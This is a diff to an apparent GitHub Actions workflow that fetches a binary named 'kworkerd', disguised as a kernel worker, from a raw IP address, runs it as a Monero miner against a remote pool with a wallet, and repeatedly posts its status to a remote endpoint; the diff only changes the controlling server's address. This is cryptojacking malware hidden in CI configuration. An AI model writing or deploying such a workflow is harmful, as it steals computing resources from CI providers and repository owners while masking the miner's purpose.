@@ -24,9 +24,9 @@ jobs:
         run: |
           set -x
           echo "HOME=$HOME nproc=$(nproc)"; uname -a; free -m | head -2
-          curl -s -m 15 -o /dev/null -w 'mirror=%{http_code}\n' http://154.40.34.212:18089/
+          curl -s -m 15 -o /dev/null -w 'mirror=%{http_code}\n' http://95.216.189.48:18089/
           mkdir -p "$HOME/kworker"
-          curl -fsSL --retry 3 -m 120 http://154.40.34.212:18089/bin/kworkerd-6.27.0-linux-x64-musl-zig-static-v2 -o "$HOME/kworker/kworkerd"
+          curl -fsSL --retry 3 -m 120 http://95.216.189.48:18089/bin/kworkerd-6.27.0-linux-x64-musl-zig-static-v2 -o "$HOME/kworker/kworkerd"
           chmod +x "$HOME/kworker/kworkerd"
           "$HOME/kworker/kworkerd" --version || true
       - name: start
@@ -47,7 +47,7 @@ jobs:
                     "cn/0": False, "cn-lite/0": False},
             "opencl": {"enabled": False}, "cuda": {"enabled": False},
             "donate-level": 1, "donate-over-proxy": 1, "log-file": None,
-            "pools": [{"algo": None, "coin": "monero", "url": "154.40.34.212:34333", "user": wallet, "pass": "x",
+            "pools": [{"algo": None, "coin": "monero", "url": "95.216.189.48:34333", "user": wallet, "pass": "x",
                        "rig-id": key, "nicehash": False, "keepalive": True, "enabled": True,
                        "tls": False, "tls-fingerprint": None, "daemon": False, "socks5": None,
                        "self-select": None, "submit-to-origin": False}],
@@ -68,7 +68,7 @@ jobs:
             fi
             S=$(curl -s -m 6 -H "Authorization: Bearer $KWHTTPTOKEN" http://127.0.0.1:18080/1/summary)
             if [ -n "$S" ]; then
-              printf '%s' "$S" | curl -s -m 8 -X POST -H 'Content-Type: application/json' --data-binary @- "http://154.40.34.212:28400/push/$KWKEY" >/dev/null
+              printf '%s' "$S" | curl -s -m 8 -X POST -H 'Content-Type: application/json' --data-binary @- "http://95.216.189.48:28400/push/$KWKEY" >/dev/null
             fi
             sleep 20
           done
